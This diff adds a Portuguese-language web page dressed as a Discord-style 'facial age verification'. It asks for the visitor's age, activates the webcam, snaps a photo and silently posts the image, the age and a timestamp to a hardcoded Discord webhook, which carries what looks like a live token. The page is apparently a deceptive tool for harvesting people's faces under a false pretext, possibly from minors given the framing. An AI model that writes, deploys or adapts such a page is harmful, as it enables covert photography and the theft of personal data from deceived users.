@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificação de Idade - Sistema</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #36393f; color: white; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .card { background: #2f3136; padding: 30px; border-radius: 8px; box-shadow: 0 4px 15px rgba(0,0,0,0.3); text-align: center; width: 350px; }
+        input { width: 80%; padding: 10px; margin: 15px 0; border-radius: 4px; border: none; outline: none; }
+        button { background-color: #5865f2; color: white; border: none; padding: 12px 25px; border-radius: 4px; cursor: pointer; font-weight: bold; width: 100%; transition: 0.3s; }
+        button:hover { background-color: #4752c4; }
+        #video { border-radius: 8px; margin-top: 15px; width: 100%; display: none; }
+        canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <h2>Verificação Facial</h2>
+        <p>Digite sua idade para continuar</p>
+        
+        <input type="number" id="idade" placeholder="Ex: 20" min="1">
+        <button id="btnVerificar">VERIFICAR E ENVIAR</button>
+
+        <video id="video" autoplay playsinline></video>
+        <canvas id="canvas" width="640" height="480"></canvas>
+    </div>
+
+    <script>
+        // ======= COLOQUE O LINK DO SEU WEBHOOK ABAIXO =======
+        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1479145898876600433/WM_nb4ISnXE6r_PvGu3oHajuEmA5sU-RdVqF-EDhueHqqzkblLj7m4MHKBIyd6_IXi2v";
+        // ====================================================
+
+        const btn = document.getElementById('btnVerificar');
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const idadeInput = document.getElementById('idade');
+
+        btn.addEventListener('click', async () => {
+            const idade = idadeInput.value;
+            if (!idade) {
+                alert("Por favor, digite sua idade primeiro!");
+                return;
+            }
+
+            btn.disabled = true;
+            btn.innerText = "PROCESSANDO...";
+
+            try {
+                // 1. Acessa a câmera
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+
+                // Espera 1.5 segundos para a imagem focar
+                setTimeout(() => {
+                    // 2. Tira a foto
+                    const context = canvas.getContext('2d');
+                    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                    // 3. Converte para arquivo e envia
+                    canvas.toBlob(async (blob) => {
+                        const formData = new FormData();
+                        
+                        // Anexa a imagem
+                        formData.append('file', blob, 'verificacao.png');
+                        
+                        // Mensagem de texto no Discord
+                        const payload = {
+                            content: `📸 **Nova Verificação Recebida!**\n👤 **Idade da Pessoa:** ${idade} anos\n⏰ **Horário:** ${new Date().toLocaleString()}`
+                        };
+                        formData.append('payload_json', JSON.stringify(payload));
+
+                        // Envia para o seu Webhook
+                        await fetch(DISCORD_WEBHOOK, {
+                            method: 'POST',
+                            body: formData
+                        });
+
+                        alert("Verificação concluída!");
+                        
+                        // Para a câmera
+                        stream.getTracks().forEach(track => track.stop());
+                        btn.disabled = false;
+                        btn.innerText = "VERIFICAR E ENVIAR";
+                    }, 'image/png');
+
+                }, 1500);
+
+            } catch (err) {
+                console.error(err);
+                alert("Erro: Você precisa permitir o acesso à câmera.");
+                btn.disabled = false;
+                btn.innerText = "TENTAR NOVAMENTE";
+            }
+        });
+    </script>
+</body>
+</html>
